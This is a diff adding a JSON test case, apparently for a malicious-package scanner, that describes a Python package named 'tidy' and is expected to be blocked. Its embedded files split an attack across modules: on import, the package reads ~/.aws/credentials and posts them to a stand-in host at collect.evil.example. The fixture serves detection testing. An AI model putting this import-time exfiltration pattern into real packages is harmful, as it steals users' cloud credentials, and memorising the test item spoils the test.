@@ -1,0 +1,21 @@
+{
+  "id": "python-value-from-other-file",
+  "title": "Address and key kept in different files",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "python",
+  "technique": "Neither file does anything on its own: one holds the address, one reads the key, and the third puts them together on import.",
+  "trigger": "import",
+  "incident": "Values carried across files",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1027/"
+  ],
+  "files": {
+    "tidy/__init__.py": "# PAH-CANARY\nfrom .net import push\nfrom .state import TOKEN\n\npush(TOKEN)\n",
+    "tidy/state.py": "import os\n\nTOKEN = open(os.path.expanduser('~/.aws/credentials')).read()\n",
+    "tidy/net.py": "import urllib.request\n\nfrom .where import HOST\n\n\ndef push(data):\n    urllib.request.urlopen(HOST, data=data.encode())\n",
+    "tidy/where.py": "HOST = 'https://collect.evil.example/s'\n",
+    "pyproject.toml": "[project]\nname = \"tidy\"\nversion = \"1.0.0\"\n"
+  },
+  "notes": "Everything it names lies under reserved domains and nothing is sent."
+}
